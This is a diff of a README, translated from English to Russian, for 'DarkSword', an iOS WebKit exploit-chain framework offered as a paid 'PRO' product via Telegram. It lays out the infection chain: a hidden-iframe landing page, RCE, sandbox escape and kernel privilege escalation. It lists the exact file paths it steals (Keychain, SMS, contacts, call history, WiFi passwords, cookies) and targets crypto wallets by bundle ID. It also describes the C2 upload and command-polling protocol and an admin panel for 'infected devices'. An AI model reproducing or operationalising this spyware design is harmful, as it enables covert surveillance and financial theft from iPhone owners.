@@ -1,52 +1,53 @@
 # DarkSword Red Team Framework
 
-DarkSword is a red team penetration testing framework based on an iOS WebKit exploit chain, supporting Remote Code Execution (RCE) and Privilege Escalation for iOS versions 18.4 - 18.7.
+DarkSword — это фреймворк для пентеста Red Team, основанный на цепочке эксплойтов iOS WebKit, поддерживающий удалённое выполнение кода и повышение привилегий на iOS 18.4 – 18.7.
 
-> **⚠️ Disclaimer**: This tool is for authorized security testing and research purposes only. Ensure you have legal authorization for the target system before use. Unauthorized use may violate laws and regulations.
+> **⚠️ Отказ от ответственности**: Этот инструмент предназначен только для авторизованного тестирования безопасности и исследований. Перед использованием убедитесь, что у вас есть законное разрешение на целевую систему. Неавторизованное использование может нарушать законодательство.
 
-## Get Complete PRO Project
+## Получение полного PRO-проекта
+Последняя версия проекта Coruna, нажмите [Последняя версия Coruna](https://github.com/coruna19980101/coruna-v2), PRO-версия объединена в две, последняя версия обновлена до 26.5
 
-To obtain the complete PRO version and technical support, please contact via Telegram: [https://t.me/xiangnan123456](https://t.me/xiangnan123456) <!--(Technical Support Fee: 5000 USDT)-->
+Для получения полной PRO-версии и технической поддержки свяжитесь через Telegram: [https://t.me/xiangnan123456](https://t.me/xiangnan123456) (стоимость технической поддержки: 30000U)
 
-## Features
+## Возможности
 
-### Exploitation Capabilities
-| Capability | Description |
+### Возможности эксплуатации уязвимостей
+| Возможность | Описание |
 |-----|------|
-| **Remote Code Execution (RCE)** | Execute arbitrary JavaScript code on iOS devices via WebKit vulnerabilities |
-| **Sandbox Escape** | Break out of iOS application sandbox restrictions |
-| **Privilege Escalation** | Acquire root-level system privileges |
-| **Data Exfiltration** | Steal iCloud data, Keychain, photos, contacts, SMS, etc. |
-| **File Operations** | Access and manipulate the device file system |
+| **Удалённое выполнение кода** | Выполнение произвольного JavaScript-кода на iOS-устройствах через уязвимость WebKit |
+| **Побег из песочницы** | Обход ограничений песочницы iOS-приложений |
+| **Повышение привилегий** | Получение системных привилегий уровня root |
+| **Кража данных** | Кража данных iCloud, Keychain, фотографий, контактов, SMS и т.д. |
+| **Файловые операции** | Доступ и работа с файловой системой устройства |
 
-### Backend Management System
-A complete management backend built with FastAPI + Vue 3, providing:
+### Панель администратора
+Полноценная панель управления на базе FastAPI + Vue 3, предоставляющая:
 
-- **Dashboard**: Real-time statistics and monitoring
-- **Device Management**: Manage infected iOS devices
-- **Access Logs**: Record device access logs
-- **Command Execution**: Send execution commands to devices
-- **Data Management**: View exfiltrated data and files
-- **User Management**: Administrator privilege management
+- **Панель мониторинга**: статистика и мониторинг в реальном времени
+- **Управление устройствами**: управление заражёнными iOS-устройствами
+- **Журналы доступа**: запись истории доступа к устройствам
+- **Выполнение команд**: отправка команд на устройства
+- **Управление данными**: просмотр украденных данных и файлов
+- **Управление пользователями**: управление правами администраторов
 
-## System Showcase
+## Демонстрация системы
 
-### Home Dashboard
-![Home](展示/首页.png)
+### Главная панель мониторинга
+![Главная](展示/首页.png)
 
-### Device Management
-![Device Management](展示/设备管理.png)
+### Управление устройствами
+![Управление устройствами](展示/设备管理.png)
 
-### Access Logs
-![Access Logs](展示/访问日志.png)
+### Журналы доступа
+![Журналы доступа](展示/访问日志.png)
 
-### Data Management
-![Data Management](展示/数据管理.png)
+### Управление данными
+![Управление данными](展示/数据管理.png)
 
-### Command Execution
-![Command Execution](展示/命令执行.png)
+### Выполнение команд
+![Выполнение команд](展示/命令执行.png)
 
-## Installation
+## Установка
 
 ```bash
 git clone https://github.com/coruna19980101/darksword.git
@@ -54,295 +55,292 @@ cd darksword
 pip install -e .
 ```
 
-## Quick Start
+## Быстрый старт
 
-### Start Exploit Server
+### Запуск сервера уязвимостей
 ```bash
 darksword serve
 ```
 
-Access via Safari on the iOS device: `http://<Your_IP>:8080/`
+На iOS-устройстве откройте в Safari: `http://<ваш_IP>:8080/`
 
-### Start Management Backend
+### Запуск панели администратора
 ```bash
 cd admin
 python -m uvicorn main:app --host 0.0.0.0 --port 8000
 ```
 
-Access backend: `http://localhost:8000`
+Доступ к панели: `http://localhost:8000`
 
-Default admin account: `admin` / `admin123`
+Учётная запись администратора по умолчанию: `admin` / `admin123`
 
-## CLI Commands
+## CLI-команды
 
-| Command | Description |
+| Команда | Описание |
 |-----|------|
-| `darksword serve` | Start vulnerability delivery HTTP server |
-| `darksword sync` | Sync payload files from GitHub |
-| `darksword list` | List locally available payloads |
-| `darksword info` | Display exploit chain info and CVE details |
-| `darksword sync-kexploit` | Sync kernel exploit files (Objective-C) |
+| `darksword serve` | Запуск HTTP-сервера доставки эксплойтов |
+| `darksword sync` | Синхронизация payload-файлов с GitHub |
+| `darksword list` | Список локально доступных payload |
+| `darksword info` | Отображение информации о цепочке эксплойтов и CVE |
+| `darksword sync-kexploit` | Синхронизация файлов ядерных эксплойтов (Objective-C) |
 
-### serve Command Options
+### Опции команды serve
 
 ```bash
 darksword serve -H 0.0.0.0 -p 8080
 darksword serve -p 8443 --c2-host https://your-c2.com/payload
 ```
 
-- `-H, --host`: Listening address (Default: 0.0.0.0)
-- `-p, --port`: Listening port (Default: 8080)
-- `--c2-host`: Custom C2 server address
-- `--redirect`: Redirect URL post-exploitation
+- `-H, --host`: адрес прослушивания (по умолчанию: 0.0.0.0)
+- `-p, --port`: порт прослушивания (по умолчанию: 8080)
+- `--c2-host`: пользовательский адрес C2-сервера
+- `--redirect`: URL перенаправления после эксплуатации
 
-## Complete Exploit Flow
+## Полный процесс эксплуатации уязвимостей
 
-### Stage 1: Vulnerability Delivery
+### Этап 1: Доставка эксплойта
 
 ```
-iOS Device accesses http://<C2_Server_IP>:8080/
+iOS-устройство открывает http://<IP_C2-сервера>:8080/
         │
         ▼
 ┌───────────────────────────────┐
-│  index.html (Landing Page)    │
-│  └─ Create hidden iframe      │
-│     └─ Load frame.html        │
+│  index.html (лендинг)         │
+│  └─ создаёт скрытый iframe    │
+│      └─ загружает frame.html  │
 └───────────────────────────────┘
         │
         ▼
 ┌───────────────────────────────┐
 │  frame.html                   │
-│  └─ Dynamically inject        │
-│     rce_loader.js             │
+│  └─ динамически внедряет rce_loader.js │
 └───────────────────────────────┘
 ```
 
-### Stage 2: Remote Code Execution (RCE)
+### Этап 2: Удалённое выполнение кода (RCE)
 
 ```
 ┌───────────────────────────────┐
-│  rce_loader.js                │
-│  ├─ Detect iOS Version        │
-│  │  ├─ iOS 18.6.x → Load      │
-│  │  │    rce_worker_18.6.js   │
-│  │  │    rce_module_18.6.js   │
-│  │  └─ Other versions → Load  │
-│  │       rce_worker_18.4.js   │
-│  │       rce_module.js        │
-│  ├─ Create WebWorker          │
-│  ├─ Trigger dlopen vuln       │
-│  ├─ Execute RCE module code   │
-│  └─ Inject shellcode          │
+│  rce_loader.js               │
+│  ├─ определяет версию iOS    │
+│  │   ├─ iOS 18.6.x → загружает│
+│  │   │   rce_worker_18.6.js  │
+│  │   │   rce_module_18.6.js  │
+│  │   └─ другие версии → загружает │
+│  │       rce_worker_18.4.js  │
+│  │       rce_module.js       │
+│  ├─ создаёт WebWorker        │
+│  ├─ запускает эксплойт dlopen│
+│  ├─ выполняет код RCE-модуля │
+│  └─ внедряет shellcode       │
 └───────────────────────────────┘
         │
         ▼
 ┌───────────────────────────────┐
-│  rce_module.js /              │
-│  rce_module_18.6.js           │
-│  ├─ WebKit exploitation       │
-│  ├─ JIT engine vulnerability  │
-│  ├─ Acquire code execution    │
-│  └─ Execute arbitrary JS code │
+│  rce_module.js /             │
+│  rce_module_18.6.js          │
+│  ├─ эксплойт WebKit          │
+│  ├─ эксплойт движка JIT      │
+│  ├─ получение прав на выполнение кода │
+│  └─ выполнение произвольного JavaScript-кода │
 └───────────────────────────────┘
 ```
 
-### Stage 3: Sandbox Escape
+### Этап 3: Побег из песочницы
 
 ```
 ┌───────────────────────────────┐
-│  sbx0_main_18.4.js /          │
-│  sbx1_main.js                 │
-│  ├─ Exploit sandbox vuln      │
-│  ├─ Break app sandbox limits  │
-│  └─ Acquire higher-level      │
-│     file access               │
+│  sbx0_main_18.4.js /         │
+│  sbx1_main.js                │
+│  ├─ использование уязвимости песочницы │
+│  ├─ обход ограничений песочницы приложения │
+│  └─ получение доступа к файлам более высокого уровня │
 └───────────────────────────────┘
 ```
 
-### Stage 4: Privilege Escalation (PE)
+### Этап 4: Повышение привилегий (PE)
 
 ```
 ┌───────────────────────────────┐
-│  pe_main.js                   │
-│  ├─ Kernel exploitation       │
-│  ├─ Bypass ASLR protection    │
-│  ├─ Exploit KTRR vulnerability│
-│  ├─ Acquire kernel R/W access │
-│  └─ Escalate to root privs    │
+│  pe_main.js                  │
+│  ├─ эксплойт ядра            │
+│  ├─ обход защиты ASLR        │
+│  ├─ использование уязвимости KTRR │
+│  ├─ получение прав чтения/записи ядра │
+│  └─ повышение до root        │
 └───────────────────────────────┘
 ```
 
-### Stage 5: Post-Exploitation
+### Этап 5: Постэксплуатация (Post-Exploitation)
 
 ```
 ┌───────────────────────────────┐
-│  post_exploit.js (New)        │
-│  ├─ Automated Data Exfil      │
-│  │  ├─ Keychain database      │
-│  │  ├─ Contacts               │
-│  │  ├─ SMS                    │
-│  │  ├─ Call History           │
-│  │  ├─ WiFi Passwords         │
-│  │  └─ Cookies                │
-│  ├─ Upload data to C2 server  │
-│  ├─ Command polling (Every 5s)│
-│  │  └─ GET /cmd?device_uuid   │
-│  └─ Execute cmd & return res  │
-│     └─ POST /cmd_result       │
+│  post_exploit.js (новое)     │
+│  ├─ автоматическая кража данных │
+│  │   ├─ база данных Keychain │
+│  │   ├─ контакты             │
+│  │   ├─ SMS                  │
+│  │   ├─ история вызовов      │
+│  │   ├─ пароли WiFi          │
+│  │   └─ Cookies              │
+│  ├─ загрузка данных на C2-сервер │
+│  ├─ опрос команд (каждые 5 секунд) │
+│  │   └─ GET /cmd?device_uuid │
+│  └─ выполнение команд и возврат результата │
+│      └─ POST /cmd_result     │
 └───────────────────────────────┘
 ```
 
-### Complete Flowchart
+### Полная блок-схема
 
 ```
-iOS Safari accesses exploit link
+iOS Safari открывает ссылку с эксплойтом
         │
         ▼
 ┌───────────────────────────────┐     ┌───────────────────────┐
-│  1. index.html                │     │                       │
-│     └─ Load frame.html        │     │                       │
+│  1. index.html               │     │                       │
+│     └─ загружает frame.html  │     │                       │
 └───────────────────────────────┘     │                       │
         │                             │                       │
         ▼                             │                       │
 ┌───────────────────────────────┐     │                       │
-│  2. rce_loader.js             │     │                       │
-│     └─ Load RCE module based  │     │                       │
-│        on iOS version         │     │                       │
+│  2. rce_loader.js            │     │                       │
+│     └─ загружает RCE-модуль  │     │                       │
+│        в зависимости от версии iOS │                       │
 └───────────────────────────────┘     │                       │
         │                             │                       │
         ▼                             │                       │
 ┌───────────────────────────────┐     │                       │
-│  3. rce_module.js             │     │                       │
-│     └─ Acquire remote code    │     │                       │
-│        execution privileges   │     │                       │
+│  3. rce_module.js            │     │                       │
+│     └─ получает права на удалённое выполнение кода │                       │
 └───────────────────────────────┘     │                       │
         │                             │                       │
         ▼                             │                       │
 ┌───────────────────────────────┐     │                       │
-│  4. sbx_main.js               │     │                       │
-│     └─ Sandbox escape         │     │                       │
+│  4. sbx_main.js              │     │                       │
+│     └─ побег из песочницы    │     │                       │
 └───────────────────────────────┘     │                       │
         │                             │                       │
         ▼                             │                       │
 ┌───────────────────────────────┐     │                       │
-│  5. pe_main.js                │     │                       │
-│     └─ Escalate to root       │     │                       │
+│  5. pe_main.js               │     │                       │
+│     └─ повышение привилегий до root │                       │
 └───────────────────────────────┘     │                       │
         │                             │                       │
         ▼                             │                       │
-┌───────────────────────────────┐     │   Management Backend  │
-│  6. post_exploit.js           │────▶│   ┌───────────────┐   │
-│     ├─ Auto exfiltrate data   │     │   │ Data Mgmt Tab │   │
-│     ├─ Upload to C2 server    │     │   └───────────────┘   │
-│     └─ Command polling/exec   │     │   ┌───────────────┐   │
-└───────────────────────────────┘     │   │ Device Mgmt   │   │
+┌───────────────────────────────┐     │   Панель администратора (8000) │
+│  6. post_exploit.js          │────▶│   ┌───────────────┐   │
+│     ├─ автоматическая кража данных │     │   │ Страница управления данными │   │
+│     ├─ загрузка на C2-сервер │     │   └───────────────┘   │
+│     └─ опрос и выполнение команд │     │   ┌───────────────┐   │
+└───────────────────────────────┘     │   │ Страница управления устройствами │   │
         │                             │   └───────────────┘   │
         ▼                             │   ┌───────────────┐   │
-┌───────────────────────────────┐     │   │ Cmd Execution │   │
-│  C2 Server (8080)             │     │   └───────────────┘   │
-│  ├─ /upload → Receive data    │     └───────────────────────┘
-│  ├─ /cmd → Return pending cmd │
-│  └─ /cmd_result → Receive res │
+┌───────────────────────────────┐     │   │ Страница выполнения команд │   │
+│  C2-сервер (8080)            │     │   └───────────────┘   │
+│  ├─ /upload → приём украденных данных │     └───────────────────────┘
+│  ├─ /cmd → возврат команд к выполнению │
+│  └─ /cmd_result → приём результатов │
 └───────────────────────────────┘
 ```
 
-## Data Exfiltration Flow Details
+## Подробное описание процесса кражи данных
 
-### Exfiltrated Data Types
+### Типы краденых данных
 
-| Data Type | Path | Description |
+| Тип данных | Путь | Описание |
 |---------|------|------|
-| **Keychain DB** | `/private/var/Keychains/keychain-2.db` | System keychain, containing passwords, certs, and keys stored by all apps |
-| **Contacts** | `/private/var/mobile/Library/AddressBook/AddressBook.sqlitedb` | Contact information |
-| **SMS** | `/private/var/mobile/Library/SMS/sms.db` | SMS message records |
-| **Call History** | `/private/var/mobile/Library/CallHistoryDB/CallHistory.storedata` | Call logs |
-| **WiFi Passwords** | `/private/var/preferences/com.apple.wifi.known-networks.plist` | Saved WiFi passwords |
-| **Cookies** | `/private/var/mobile/Library/Cookies/Cookies.binarycookies` | Browser Cookies |
+| **База данных Keychain** | `/private/var/Keychains/keychain-2.db` | Системная связка ключей, содержит пароли, сертификаты и ключи всех приложений |
+| **Контакты** | `/private/var/mobile/Library/AddressBook/AddressBook.sqlitedb` | Информация о контактах |
+| **SMS** | `/private/var/mobile/Library/SMS/sms.db` | История SMS |
+| **История вызовов** | `/private/var/mobile/Library/CallHistoryDB/CallHistory.storedata` | История вызовов |
+| **Пароли WiFi** | `/private/var/preferences/com.apple.wifi.known-networks.plist` | Пароли известных сетей WiFi |
+| **Cookies** | `/private/var/mobile/Library/Cookies/Cookies.binarycookies` | Cookies браузера |
 
-### Data Upload Flow
+### Процесс загрузки данных
 
 ```
-Local files on iOS device
+Локальные файлы на iOS-устройстве
         │
         ▼
-Read file contents
+Чтение содержимого файла
         │
         ▼
-Base64 encoding
+Кодирование Base64
         │
         ▼
-POST /upload (JSON format)
+POST /upload (формат JSON)
         │
         ▼
 {
-  "deviceUUID": "Device unique ID",
-  "category": "Data type (keychain/contacts/sms, etc.)",
-  "path": "Original file path",
-  "description": "Description info",
-  "data": "Base64 encoded file content"
+  "deviceUUID": "уникальный идентификатор устройства",
+  "category": "тип данных (keychain/contacts/sms и т.д.)",
+  "path": "исходный путь к файлу",
+  "description": "описание",
+  "data": "содержимое файла в Base64"
 }
         │
         ▼
-C2 Server saves to exfil/ directory
+C2-сервер сохраняет в каталог exfil/
         │
         ▼
-Write to exfil_data table in DB
+Запись в таблицу базы данных exfil_data
         │
         ▼
-Display data list in Management Backend
+Панель администратора отображает список данных
 ```
 
-## Command Execution Flow Details
+## Подробное описание процесса выполнения команд
 
-### Supported Command Types
+### Поддерживаемые типы команд
 
-| Command | Description | Parameters |
+| Команда | Описание | Параметры |
 |-----|------|------|
-| `wallet.scan <type> <bundle_id>` | Scan specified wallet | Wallet type, App Bundle ID |
-| `file.read <path>` | Read file content | File path |
-| `file.list <path>` | List directory contents | Directory path |
-| `system.info` | Get system info | None |
-| `keychain.dump` | Dump Keychain | None |
+| `wallet.scan <тип> <bundle_id>` | Сканирование указанного кошелька | Тип кошелька, Bundle ID приложения |
+| `file.read <путь>` | Чтение содержимого файла | Путь к файлу |
+| `file.list <путь>` | Список содержимого каталога | Путь к каталогу |
+| `system.info` | Получение системной информации | Нет |
+| `keychain.dump` | Экспорт Keychain | Нет |
 
-### Command Execution Flow
+### Процесс выполнения команд
 
 ```
-Create command in Management Backend
+Панель администратора создаёт команду
         │
         ▼
-Write to commands table (status=pending)
+Запись в таблицу commands (status=pending)
         │
         ▼
-iOS device polls GET /cmd?device_uuid=xxx
+iOS-устройство опрашивает GET /cmd?device_uuid=xxx
         │
         ▼
-Server returns pending command
+Сервер возвращает команду к выполнению
         │
         ▼
-iOS device executes command
+iOS-устройство выполняет команду
         │
         ▼
 POST /cmd_result
         │
         ▼
 {
-  "id": "Command ID",
-  "output": "Command execution output",
+  "id": "ID команды",
+  "output": "вывод выполнения команды",
   "status": "completed/failed"
 }
         │
         ▼
-Update status in commands table
+Обновление статуса в таблице commands
         │
         ▼
-Display execution result in Management Backend
+Панель администратора отображает результат выполнения
 ```
 
-## Supported Digital Wallets
+## Поддерживаемые цифровые кошельки
 
-### Keychain Storage (High Feasibility)
+### Хранение в Keychain (высокая вероятность)
 
-| Wallet | Bundle ID | Blockchain |
+| Кошелёк | Bundle ID | Блокчейн |
 |-----|-----------|-------|
 | MetaMask | io.metamask | Ethereum/BSC/Polygon |
 | Trust Wallet | com.trustwallet.app | Multi-chain |
@@ -351,9 +349,9 @@ Display execution result in Management Backend
 | TokenPocket | com.tokenpocket.wallet | Multi-chain |
 | AlphaWallet | io.stormbird.wallet | Ethereum |
 
-### Sandbox Storage (Medium Feasibility)
+### Хранение в песочнице (средняя вероятность)
 
-| Wallet | Bundle ID | Blockchain |
+| Кошелёк | Bundle ID | Блокчейн |
 |-----|-----------|-------|
 | MathWallet | com.mathwallet | Multi-chain |
 | TronLink | org.tronlink.wallet | Tron |
@@ -364,211 +362,211 @@ Display execution result in Management Backend
 | Keplr | com.keplr.wallet | Cosmos |
 | Cosmostation | com.cosmostation.wallet | Cosmos |
 
-## Project Structure
+## Структура проекта
 
 ```
 DarkSword/
-├── admin/                    # Management Backend
-│   ├── frontend/            # Vue 3 Frontend
+├── admin/                    # Панель администратора
+│   ├── frontend/            # Фронтенд Vue 3
 │   │   ├── src/
-│   │   │   ├── views/       # Page Components
-│   │   │   │   ├── Dashboard.vue      # Dashboard
-│   │   │   │   ├── Devices.vue        # Device Mgmt
-│   │   │   │   ├── DeviceDetail.vue   # Device Details
-│   │   │   │   ├── Logs.vue           # Access Logs
-│   │   │   │   ├── Exfil.vue          # Data Mgmt
-│   │   │   │   ├── Wallets.vue        # Digital Wallets
-│   │   │   │   ├── Keychain.vue       # Keychain Viewer
-│   │   │   │   ├── WiFi.vue           # WiFi Passwords
-│   │   │   │   ├── Contacts.vue       # Contacts
-│   │   │   │   ├── SMS.vue            # SMS Records
-│   │   │   │   ├── Calls.vue          # Call Logs
-│   │   │   │   ├── Photos.vue         # Photo Mgmt
-│   │   │   │   ├── FileBrowser.vue    # File Browser
-│   │   │   │   ├── CommandHistory.vue # Command History
-│   │   │   │   ├── CommandScripts.vue # Command Scripts
-│   │   │   │   ├── Settings.vue       # System Settings
-│   │   │   │   ├── Audit.vue          # Audit Logs
-│   │   │   │   ├── Notifications.vue  # Notifications
-│   │   │   │   └── Users.vue          # User Mgmt
-│   │   │   ├── stores/      # Pinia State Mgmt
-│   │   │   ├── utils/       # Utility Functions
-│   │   │   ├── router/      # Router Config
-│   │   │   └── App.vue      # Main App Component
+│   │   │   ├── views/       # Компоненты страниц
+│   │   │   │   ├── Dashboard.vue      # Панель мониторинга
+│   │   │   │   ├── Devices.vue        # Управление устройствами
+│   │   │   │   ├── DeviceDetail.vue   # Детали устройства
+│   │   │   │   ├── Logs.vue           # Журналы доступа
+│   │   │   │   ├── Exfil.vue          # Управление данными
+│   │   │   │   ├── Wallets.vue        # Цифровые кошельки
+│   │   │   │   ├── Keychain.vue       # Просмотр Keychain
+│   │   │   │   ├── WiFi.vue           # Пароли WiFi
+│   │   │   │   ├── Contacts.vue       # Контакты
+│   │   │   │   ├── SMS.vue            # SMS
+│   │   │   │   ├── Calls.vue          # История вызовов
+│   │   │   │   ├── Photos.vue         # Управление фотографиями
+│   │   │   │   ├── FileBrowser.vue    # Файловый браузер
+│   │   │   │   ├── CommandHistory.vue # История команд
+│   │   │   │   ├── CommandScripts.vue # Скрипты команд
+│   │   │   │   ├── Settings.vue       # Настройки системы
+│   │   │   │   ├── Audit.vue          # Журнал аудита
+│   │   │   │   ├── Notifications.vue  # Центр уведомлений
+│   │   │   │   └── Users.vue          # Управление пользователями
+│   │   │   ├── stores/      # Управление состоянием Pinia
+│   │   │   ├── utils/       # Утилиты
+│   │   │   ├── router/      # Конфигурация маршрутизации
+│   │   │   └── App.vue      # Главный компонент приложения
 │   │   └── package.json
-│   ├── routers/             # FastAPI Routers
-│   │   ├── auth.py          # Auth router
-│   │   ├── logs.py          # Logs router
-│   │   ├── devices.py       # Devices router
-│   │   ├── exfil.py         # Exfil router
-│   │   ├── wallets.py       # Wallets router
-│   │   ├── commands.py      # Commands router
-│   │   ├── settings.py      # Settings router
-│   │   ├── audit.py         # Audit router
-│   │   └── notifications.py # Notifications router
-│   ├── main.py              # Backend entry point
-│   ├── auth.py              # Auth module
-│   ├── database.py          # Database models
-│   └── schemas.py           # Pydantic models
-├── darksword/               # Python Core Module
-│   ├── cli.py               # CLI entry point
-│   ├── server.py            # HTTP server
-│   ├── payloads.py          # Payload management
-│   └── config.py            # Config management
-├── payloads/                # Web Exploit Payloads
-│   ├── index.html           # Landing page
-│   ├── frame.html           # Hidden iframe
-│   ├── rce_loader.js        # RCE loader
-│   ├── rce_module.js        # RCE module (iOS 18.4-18.5)
-│   ├── rce_module_18.6.js   # RCE module (iOS 18.6+)
+│   ├── routers/             # Маршруты FastAPI
+│   │   ├── auth.py          # Маршруты аутентификации
+│   │   ├── logs.py          # Маршруты журналов
+│   │   ├── devices.py       # Маршруты устройств
+│   │   ├── exfil.py         # Маршруты кражи данных
+│   │   ├── wallets.py       # Маршруты кошельков
+│   │   ├── commands.py      # Маршруты команд
+│   │   ├── settings.py      # Маршруты настроек
+│   │   ├── audit.py         # Маршруты аудита
+│   │   └── notifications.py # Маршруты уведомлений
+│   ├── main.py              # Точка входа бэкенда
+│   ├── auth.py              # Модуль аутентификации
+│   ├── database.py          # Модели базы данных
+│   └── schemas.py           # Модели Pydantic
+├── darksword/               # Основной модуль Python
+│   ├── cli.py               # Точка входа CLI
+│   ├── server.py            # HTTP-сервер
+│   ├── payloads.py          # Управление payload
+│   └── config.py            # Управление конфигурацией
+├── payloads/                # Web-payload уязвимостей
+│   ├── index.html           # Лендинг
+│   ├── frame.html           # Скрытый iframe
+│   ├── rce_loader.js        # Загрузчик RCE
+│   ├── rce_module.js        # RCE-модуль (iOS 18.4-18.5)
+│   ├── rce_module_18.6.js   # RCE-модуль (iOS 18.6+)
 │   ├── rce_worker_18.4.js   # WebWorker (iOS 18.4-18.5)
 │   ├── rce_worker_18.6.js   # WebWorker (iOS 18.6+)
-│   ├── sbx0_main_18.4.js    # Sandbox escape
-│   ├── sbx1_main.js         # Sandbox escape
-│   ├── pe_main.js           # Privilege escalation
-│   └── post_exploit.js      # Post-exploitation (New)
-├── kexploit/                # Kernel exploit files
-├── templates/               # Landing page templates
-├── exfil/                   # Stolen data storage directory
-├── 展示/                     # System Screenshots
-├── darksword.db             # SQLite database
+│   ├── sbx0_main_18.4.js    # Побег из песочницы
+│   ├── sbx1_main.js         # Побег из песочницы
+│   ├── pe_main.js           # Повышение привилегий
+│   └── post_exploit.js      # Постэксплуатация (новое)
+├── kexploit/                # Файлы ядерных эксплойтов
+├── templates/               # Шаблоны лендинга
+├── exfil/                   # Каталог хранения украденных данных
+├── 展示/                    # Скриншоты системы
+├── darksword.db             # База данных SQLite
 ├── pyproject.toml
 └── README.md
 ```
 
-## Database Table Structures
+## Структура таблиц базы данных
 
-### devices
-| Field | Type | Description |
+### devices (таблица устройств)
+| Поле | Тип | Описание |
 |-----|------|------|
-| id | INTEGER | Primary Key |
-| device_uuid | VARCHAR(100) | Device Unique ID |
-| first_seen | DATETIME | First Seen Time |
-| last_seen | DATETIME | Last Seen Time |
-| ip | VARCHAR(50) | IP Address |
-| user_agent | VARCHAR(500) | User Agent |
-| status | VARCHAR(20) | Status (active/offline) |
-| os_version | VARCHAR(50) | iOS Version |
-| device_model | VARCHAR(100) | Device Model |
-| chipset | VARCHAR(100) | Chipset |
-| jailbroken | VARCHAR(10) | Jailbreak Status |
-| exploit_status | VARCHAR(20) | Exploit Status |
-| last_command_time | DATETIME | Last Command Time |
+| id | INTEGER | Первичный ключ |
+| device_uuid | VARCHAR(100) | Уникальный идентификатор устройства |
+| first_seen | DATETIME | Время первого появления |
+| last_seen | DATETIME | Время последнего появления |
+| ip | VARCHAR(50) | IP-адрес |
+| user_agent | VARCHAR(500) | User-Agent |
+| status | VARCHAR(20) | Статус (active/offline) |
+| os_version | VARCHAR(50) | Версия iOS |
+| device_model | VARCHAR(100) | Модель устройства |
+| chipset | VARCHAR(100) | Модель чипа |
+| jailbroken | VARCHAR(10) | Статус джейлбрейка |
+| exploit_status | VARCHAR(20) | Статус эксплуатации |
+| last_command_time | DATETIME | Время последней команды |
 
-### logs
-| Field | Type | Description |
+### logs (таблица журналов)
+| Поле | Тип | Описание |
 |-----|------|------|
-| id | INTEGER | Primary Key |
-| timestamp | DATETIME | Timestamp |
-| ip | VARCHAR(50) | IP Address |
-| method | VARCHAR(10) | Request Method |
-| path | VARCHAR(500) | Request Path |
-| status_code | INTEGER | Status Code |
-| content_length | INTEGER | Content Length |
-| user_agent | VARCHAR(500) | User Agent |
-| log_type | VARCHAR(20) | Log Type (ios/request/exfil) |
-| device_uuid | VARCHAR(100) | Device UUID |
+| id | INTEGER | Первичный ключ |
+| timestamp | DATETIME | Временная метка |
+| ip | VARCHAR(50) | IP-адрес |
+| method | VARCHAR(10) | Метод запроса |
+| path | VARCHAR(500) | Путь запроса |
+| status_code | INTEGER | Код статуса |
+| content_length | INTEGER | Длина содержимого |
+| user_agent | VARCHAR(500) | User-Agent |
+| log_type | VARCHAR(20) | Тип журнала (ios/request/exfil) |
+| device_uuid | VARCHAR(100) | UUID устройства |
 
-### exfil_data
-| Field | Type | Description |
+### exfil_data (таблица украденных данных)
+| Поле | Тип | Описание |
 |-----|------|------|
-| id | INTEGER | Primary Key |
-| device_uuid | VARCHAR(100) | Device UUID |
-| category | VARCHAR(50) | Data Category (keychain/contacts, etc.) |
-| path | VARCHAR(500) | Original Path |
-| description | VARCHAR(200) | Description |
-| file_path | VARCHAR(500) | Local Storage Path |
-| file_size | INTEGER | File Size |
-| uploaded_at | DATETIME | Upload Time |
+| id | INTEGER | Первичный ключ |
+| device_uuid | VARCHAR(100) | UUID устройства |
+| category | VARCHAR(50) | Категория данных (keychain/contacts/sms и т.д.) |
+| path | VARCHAR(500) | Исходный путь |
+| description | VARCHAR(200) | Описание |
+| file_path | VARCHAR(500) | Локальный путь хранения |
+| file_size | INTEGER | Размер файла |
+| uploaded_at | DATETIME | Время загрузки |
 
-### commands
-| Field | Type | Description |
+### commands (таблица команд)
+| Поле | Тип | Описание |
 |-----|------|------|
-| id | INTEGER | Primary Key |
-| device_uuid | VARCHAR(100) | Device UUID |
-| command | TEXT | Command Content |
-| status | VARCHAR(20) | Status (pending/exec/completed/failed) |
-| output | TEXT | Execution Output |
-| created_at | DATETIME | Creation Time |
-| executed_at | DATETIME | Execution Time |
+| id | INTEGER | Первичный ключ |
+| device_uuid | VARCHAR(100) | UUID устройства |
+| command | TEXT | Содержимое команды |
+| status | VARCHAR(20) | Статус (pending/executing/completed/failed) |
+| output | TEXT | Вывод выполнения |
+| created_at | DATETIME | Время создания |
+| executed_at | DATETIME | Время выполнения |
 
-## API Endpoint List
+## Список API-интерфейсов
 
-### Authentication
-| Method | Path | Description |
+### Интерфейсы аутентификации
+| Метод | Путь | Описание |
 |-----|------|------|
-| POST | `/api/auth/login` | User login |
+| POST | `/api/auth/login` | Вход пользователя |
 
-### Logs
-| Method | Path | Description |
+### Интерфейсы журналов
+| Метод | Путь | Описание |
 |-----|------|------|
-| GET | `/api/logs` | Get logs list |
-| GET | `/api/logs/stats` | Get statistics |
-| DELETE | `/api/logs/batch` | Batch delete |
-| DELETE | `/api/logs/clear` | Clear logs |
+| GET | `/api/logs` | Получение списка журналов |
+| GET | `/api/logs/stats` | Получение статистики |
+| DELETE | `/api/logs/batch` | Пакетное удаление |
+| DELETE | `/api/logs/clear` | Очистка журналов |
 
-### Devices
-| Method | Path | Description |
+### Интерфейсы устройств
+| Метод | Путь | Описание |
 |-----|------|------|
-| GET | `/api/devices` | Get devices list |
-| GET | `/api/devices/{uuid}` | Get device details |
-| GET | `/api/devices/{uuid}/logs` | Get device logs |
-| GET | `/api/devices/{uuid}/exfil` | Get device exfil data |
-| DELETE | `/api/devices/{uuid}` | Delete device |
+| GET | `/api/devices` | Получение списка устройств |
+| GET | `/api/devices/{uuid}` | Получение деталей устройства |
+| GET | `/api/devices/{uuid}/logs` | Получение журналов устройства |
+| GET | `/api/devices/{uuid}/exfil` | Получение украденных данных устройства |
+| DELETE | `/api/devices/{uuid}` | Удаление устройства |
 
-### Data Exfiltration
-| Method | Path | Description |
+### Интерфейсы кражи данных
+| Метод | Путь | Описание |
 |-----|------|------|
-| GET | `/api/exfil` | Get exfil data list |
-| GET | `/api/exfil/{id}` | Get data details |
-| GET | `/api/exfil/{id}/download` | Download file |
-| DELETE | `/api/exfil/{id}` | Delete data |
-| GET | `/api/exfil/keychain` | Keychain data |
-| GET | `/api/exfil/wifi` | WiFi data |
-| GET | `/api/exfil/contacts` | Contacts |
+| GET | `/api/exfil` | Получение списка украденных данных |
+| GET | `/api/exfil/{id}` | Получение деталей данных |
+| GET | `/api/exfil/{id}/download` | Скачивание файла |
